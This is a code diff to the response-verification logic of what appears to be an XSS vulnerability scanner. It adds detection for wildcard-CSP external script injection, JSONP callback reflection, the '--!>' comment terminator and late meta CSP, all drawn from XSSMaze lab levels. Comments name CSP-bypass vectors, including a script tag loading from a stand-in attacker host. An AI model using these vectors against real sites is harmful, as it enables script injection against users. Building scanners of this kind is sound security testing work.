@@ -236,6 +236,69 @@ def _csp_blocks_js_uri(headers: dict | None,
     return _csp_blocks_family(headers, "uri", html)
 
 
+def _external_script_allowed(headers: dict | None, html: str | None,
+                             src_url: str) -> bool:
+    """Phase 267: is an injected external ``<script src=...>`` allowed?
+
+    ``script-src *`` (XSSMaze cspbypass-level6) blocks inline scripts and
+    handlers but explicitly allows network script sources, so an injected
+    ``<script src=//attacker/x.js>`` is the working vector.  Returns True
+    only when every enforcing policy allows the URL's host/scheme; with no
+    CSP at all it returns False because this helper only exists for the
+    CSP-wildcard case (the normal inline ladder already covers no-CSP pages).
+    """
+    import urllib.parse
+    from . import csp as csp_mod
+
+    pol = csp_mod.policies(headers, html)
+    policies = [p for p in (pol.get("enforcing") or []) if p]
+    if not policies:
+        return False
+    try:
+        parts = urllib.parse.urlsplit(src_url or "")
+    except Exception:
+        return False
+    host = (parts.hostname or "").lower()
+    scheme = (parts.scheme or "").lower()
+    if not host:
+        return False
+    for policy in policies:
+        directives = csp_mod.parse_csp(policy)
+        sources = csp_mod.family_sources(directives, "elem")
+        if not sources:
+            continue
+        allowed = False
+        for source in sources:
+            low = source.lower()
+            if low == "*":
+                if scheme in ("", "http", "https"):
+                    allowed = True
+                    break
+                continue
+            if low.startswith("'") or low.endswith(":"):
+                if low.endswith(":") and scheme and low[:-1] == scheme:
+                    allowed = True
+                    break
+                continue
+            parsed = urllib.parse.urlsplit(
+                low if "://" in low else "//" + low)
+            if parsed.scheme and scheme and parsed.scheme.lower() != scheme:
+                continue
+            src_host = (parsed.hostname or "").lower()
+            if not src_host:
+                continue
+            if src_host.startswith("*."):
+                if host.endswith(src_host[1:]) or host == src_host[2:]:
+                    allowed = True
+                    break
+            elif src_host == host:
+                allowed = True
+                break
+        if not allowed:
+            return False
+    return True
+
+
 def _token_in_js_string(script_text: str, token: str) -> bool:
     """Heuristic: is the token trapped inside a JS string literal in a
     non-executable position?
@@ -547,6 +610,14 @@ def _survival_candidates(payload: str) -> list:
 #: sandbox is not qualified to hold.
 _SANDBOX_EXEMPT_CONTEXTS = frozenset({
     "mutation_xss", "template_angular", "css_context",
+    # Phase 267: external <script src> is confirmed from the injected tag +
+    # the CSP source list (wildcard/scheme/host), not from inline text; the
+    # static sandbox does not fetch external scripts and cannot judge it.
+    "external_script",
+    # Phase 267: a pure JavaScript response (JSONP endpoint) has no HTML
+    # node tree for the HTML sandbox to judge; confirmation is a direct
+    # alert/prompt/confirm call carrying the token in the JS response body.
+    "js_response",
 })
 
 
@@ -586,7 +657,18 @@ def verify_semantic(response_text: str, token: str,
         response_headers: Optional dict of HTTP response headers. Used to
             detect CSP policies that block inline script execution.
     """
-    verdict = _verify_semantic_impl(response_text, token, response_headers)
+    # Phase 267: HTML5 treats ``--!>`` as a comment terminator just like
+    # ``-->`` (XSSMaze commentinj-level5).  lxml/BeautifulSoup only knows
+    # ``-->``, so normalize the HTML5 spelling before BOTH the structural
+    # verifier and the sandbox judge see the document.  Both phases, structural
+    # confirmation and the sandbox gate, see this same normalized copy.
+    parsed_text = (response_text.replace("--!>", "-->")
+                   if "--!>" in (response_text or "") else response_text)
+    verdict = _verify_semantic_impl(parsed_text, token, response_headers)
+    # Phase 267: JavaScript (JSONP) responses are judged as script text, not
+    # as an HTML DOM; the HTML sandbox must neither veto nor promote them.
+    if verdict.get("context") == "js_response":
+        return verdict
     if os.environ.get("XSS_SANDBOX_GATE", "1") == "0":
         return verdict
     headers = response_headers or {}
@@ -598,10 +680,10 @@ def verify_semantic(response_text: str, token: str,
     # false negative the browser would not have.
     from . import csp as _csp_gate_mod
     csp_present = bool(_csp_gate_mod.policies(
-        headers, response_text)["enforcing"])
+        headers, parsed_text)["enforcing"])
     try:
         from .sandbox import judge
-        sv = judge(response_text, token, sink="parser")
+        sv = judge(parsed_text, token, sink="parser")
     except Exception as exc:
         # Keep the pre-sandbox verdict -- a scan must not die on one response.
         # But say so, loudly and once: a gate that silently throws is a gate
@@ -675,8 +757,12 @@ def _verify_semantic_impl(response_text: str, token: str,
     # -- CSP gate: if a strict Content-Security-Policy blocks inline scripts,
     #    reflected <script>/on* handlers won't execute in a real browser.
     #    Both delivery channels count: the response header AND a
-    #    <meta http-equiv="Content-Security-Policy"> in the body. --
-    csp_blocks = _csp_blocks_inline(response_headers, response_text)
+    #    <meta http-equiv="Content-Security-Policy"> in the body encoded
+    #    BEFORE the token.  A meta policy parsed after an injected script
+    #    cannot retroactively block that script (Phase 267, XSSMaze
+    #    modern-bypass-level23 meta-CSP pre-execution race). --
+    html_before_token = response_text[:idx]
+    csp_blocks = _csp_blocks_inline(response_headers, html_before_token)
 
     # -- Raw RCDATA gate BEFORE structural parsing (Phase 35 hardening). --
     #    lxml's HTML tree fixup can hoist a tag written inside
@@ -688,6 +774,31 @@ def _verify_semantic_impl(response_text: str, token: str,
     if _in_rcdata_raw(response_text, idx):
         return {"confirmed": False, "context": "html_element",
                 "detail": "token reflected inside RCDATA element (inert text)"}
+
+    # Phase 267: pure JavaScript responses (JSONP endpoints served as
+    # application/javascript) have no HTML structure to parse.  A callback
+    # parameter reflected into `alert\`token\`//` executes when the response
+    # is loaded as a script; confirm only a direct danger-call carrying the
+    # token, never a bare token echo.
+    try:
+        _ct = str((response_headers or {}).get("Content-Type") or "").lower()
+    except Exception:
+        _ct = ""
+    if "javascript" in _ct or "ecmascript" in _ct:
+        if re.search(
+                # Phase 267 follow-up: JSONP wrappers put the callback in an
+                # expression (``/**/ typeof CALLBACK === 'function' && ...``),
+                # so do not anchor at line start.  The lookbehind still
+                # rejects HTML markup (``<script>alert(...)``) and matches
+                # embedded in quoted string literals.
+                r"(?<![\"'`\\>])\b(?:alert|prompt|confirm)\s*[\(\`]\s*['\"\`]?"
+                + re.escape(token), response_text):
+            return {"confirmed": True, "context": "js_response",
+                    "detail": "token passed to a danger call in a JavaScript "
+                              "(JSONP) response body"}
+        return {"confirmed": False, "context": "js_response",
+                "detail": "token in JavaScript response but not as a "
+                          "top-level danger call (HTML parsing does not apply)"}
 
     # -- Structural confirmation (authoritative) -------------------------
     token_attr_host = None
@@ -782,17 +893,27 @@ def _structural_confirm(soup, token: str, csp_blocks: bool,
     """Authoritative BeautifulSoup-based confirmation (verify_semantic
     steps 1-4).  Returns a verdict dict or None when no structural sink
     matched and parsing should fall through to the raw-text fallback."""
-    # 1) token inside a real <script> element's text
+    # Phase 267: policies declared AFTER the injected token must not be
+    # consulted -- a <meta CSP> parsed later cannot block a script that
+    # already ran while the document was streaming.  Header policies are
+    # unaffected; only the body copy is truncated at the token position.
+    csp_html = html
+    if html:
+        _tok_pos = html.find(token)
+        if _tok_pos >= 0:
+            csp_html = html[:_tok_pos]
+    # 1) token inside a real <script> element's text (or an external src
+    #    whose host a wildcard CSP allows -- Phase 267)
     for s in soup.find_all("script"):
+        if _is_in_rcdata(s):
+            continue
         if token in (s.get_text() or ""):
             # RCDATA guard: <script> inside textarea/title/xmp is inert
-            if _is_in_rcdata(s):
-                continue
             # CSP guard: strict CSP blocks inline script execution.
             # Phase 36 exception: a script carrying a nonce declared in
             # the CSP header itself is allowed (nonce-leak exploit).
             if csp_blocks and not _script_nonce_allowed(
-                    s, response_headers, html):
+                    s, response_headers, csp_html):
                 return {"confirmed": False, "context": "script_block",
                         "detail": "token in <script> but CSP blocks inline execution"}
             # JS string trapping: token inside a properly escaped string
@@ -802,6 +923,12 @@ def _structural_confirm(soup, token: str, csp_blocks: bool,
                 continue
             return {"confirmed": True, "context": "script_block",
                     "detail": "token reflected inside <script> element text"}
+        _src = s.get("src")
+        if (isinstance(_src, str) and token in _src
+                and _external_script_allowed(response_headers, csp_html, _src)):
+            return {"confirmed": True, "context": "external_script",
+                    "detail": "token in external <script src> whose host CSP "
+                              "explicitly allows"}
 
     # 2) token inside an event-handler attr, or a javascript: URI
     for tag in soup.find_all(True):
@@ -814,7 +941,7 @@ def _structural_confirm(soup, token: str, csp_blocks: bool,
             if not isinstance(val, str):
                 continue
             if attr.lower().startswith("on") and token in val:
-                if _csp_blocks_attr(response_headers, html):
+                if _csp_blocks_attr(response_headers, csp_html):
                     return {"confirmed": False, "context": "event_handler",
                             "detail": f"token in {attr} but CSP blocks inline "
                                       "handler execution"}
@@ -839,7 +966,7 @@ def _structural_confirm(soup, token: str, csp_blocks: bool,
                 el = (tag.name or "").lower()
                 attr_l = attr.lower()
                 if (el, attr_l) in _JS_URI_EXECUTES:
-                    if csp_blocks and _csp_blocks_js_uri(response_headers, html):
+                    if csp_blocks and _csp_blocks_js_uri(response_headers, csp_html):
                         return {"confirmed": False, "context": "url_javascript",
                                 "detail": "token in javascript: URI but CSP "
                                           "blocks script execution"}
@@ -847,7 +974,7 @@ def _structural_confirm(soup, token: str, csp_blocks: bool,
                             "detail": f"token reflected in {el}.{attr_l}"
                                       f"=javascript: URI"}
                 if (el, attr_l) in _JS_URI_ACTIVATION:
-                    if csp_blocks and _csp_blocks_js_uri(response_headers, html):
+                    if csp_blocks and _csp_blocks_js_uri(response_headers, csp_html):
                         return {"confirmed": False, "context": "url_javascript",
                                 "detail": "token in javascript: URI but CSP "
                                           "blocks script execution"}
@@ -869,7 +996,7 @@ def _structural_confirm(soup, token: str, csp_blocks: bool,
             if not isinstance(val, str):
                 continue
             if attr.lower().lstrip("/").startswith("on") and token in val and attr.lower() != "on":
-                if _csp_blocks_attr(response_headers, html):
+                if _csp_blocks_attr(response_headers, csp_html):
                     return {"confirmed": False, "context": "event_handler",
                             "detail": f"token in {attr} but CSP blocks inline "
                                       "handler execution"}
